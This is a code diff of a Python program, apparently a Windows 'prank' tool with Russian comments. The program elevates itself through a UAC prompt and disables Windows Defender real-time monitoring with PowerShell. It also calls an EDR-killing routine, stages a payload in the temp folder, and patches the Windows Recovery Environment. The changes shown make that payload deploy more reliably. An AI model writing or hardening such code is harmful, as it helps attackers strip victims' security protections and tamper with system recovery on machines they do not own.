@@ -27,7 +27,6 @@ def is_compiled():
     return bool(getattr(sys, "frozen", False) or hasattr(sys, "__compiled__"))
 
 def app_base():
-    # fix: для onefile assets лежат рядом с stable-копией, не в temp
     if is_compiled():
         if os.path.exists(os.path.join(APP_DIR, "assets")):
             return APP_DIR
@@ -35,24 +34,18 @@ def app_base():
     return os.path.dirname(os.path.abspath(__file__))
 
 def stable_exe():
-    """
-    fix: onefile удаляет temp при выходе. копируем себя + assets
-    в постоянное место ДО elevate, чтобы UAC-ребёнок имел живой путь.
-    """
     if not is_compiled():
+        # fix: .py не копируем как exe — сразу говорим, что payload неполный
         return sys.executable, list(sys.argv[1:])
     os.makedirs(APP_DIR, exist_ok=True)
-    # копируем exe
     try:
         if os.path.abspath(sys.executable) != os.path.abspath(STABLE_EXE):
             shutil.copy2(sys.executable, STABLE_EXE)
     except Exception as e:
         log(f"stable_exe copy FAIL: {e}")
         return sys.executable, list(sys.argv[1:])
-    # fix: копируем assets рядом со stable exe
     src_assets = os.path.join(os.path.dirname(os.path.abspath(sys.executable)), "assets")
     if not os.path.isdir(src_assets):
-        # onefile: assets могут быть в _internal/assets
         cand = os.path.join(os.path.dirname(os.path.abspath(sys.executable)), "_internal", "assets")
         if os.path.isdir(cand):
             src_assets = cand
@@ -70,6 +63,9 @@ def elevate():
         return
     log("not admin, elevating")
     exe, args = stable_exe()
+    if not os.path.exists(exe):
+        log(f"FATAL: cannot elevate, exe not found: {exe}")
+        sys.exit(1)
     params = subprocess.list2cmdline(args)
     ctypes.windll.shell32.ShellExecuteW(None, "runas", exe, params, None, 1)
     sys.exit(0)
@@ -89,8 +85,6 @@ def run_hidden(cmd):
         return None
 
 def disable_defender():
-    # ВАЖНО: при включённом Tamper Protection это не сработает.
-    # обхода tamper здесь нет — это принципиальное ограничение.
     ps = [
         "powershell", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command",
         "try { Set-MpPreference -DisableRealtimeMonitoring $true } catch {}; "
@@ -110,6 +104,11 @@ def kill_edr():
 
 def install_recovery_payload():
     exe = STABLE_EXE if os.path.exists(STABLE_EXE) else sys.executable
+    if not is_compiled():
+        log("WARN: running as .py, not compiled exe — payload incomplete")
+    if not os.path.exists(exe):
+        log(f"FATAL: source exe not found: {exe}")
+        return None
     base = app_base()
     payload = os.path.join(tempfile.gettempdir(), "prank_payload")
     if os.path.abspath(base) == os.path.abspath(payload):
@@ -122,7 +121,7 @@ def install_recovery_payload():
         log("copied exe to payload")
     except Exception as e:
         log(f"copy exe FAIL: {e}")
-    # fix: assets берём из app_base(), где stable_exe их положил
+        return None
     assets_src = os.path.join(base, "assets")
     if os.path.isdir(assets_src):
         try:
@@ -132,7 +131,6 @@ def install_recovery_payload():
             log(f"copy assets FAIL: {e}")
     else:
         log(f"assets not found at {assets_src}")
-    # fix: копируем _internal (nuitka standalone) рядом, если есть
     internal = os.path.join(base, "_internal")
     if os.path.isdir(internal):
         try:
@@ -149,6 +147,9 @@ def install_recovery_payload():
                     shutil.copy2(s, d)
             except Exception:
                 pass
+    if not os.path.exists(os.path.join(payload, "prank.exe")):
+        log("FATAL: prank.exe missing in payload")
+        return None
     log(f"payload ready: {payload}")
     return payload
 
@@ -183,6 +184,9 @@ def main():
     disable_defender()
     kill_edr()
     payload = install_recovery_payload()
+    if not payload:
+        log("ABORT: payload not ready")
+        return
     patch_ok = False
     try:
         from winre_patch import patch_winre
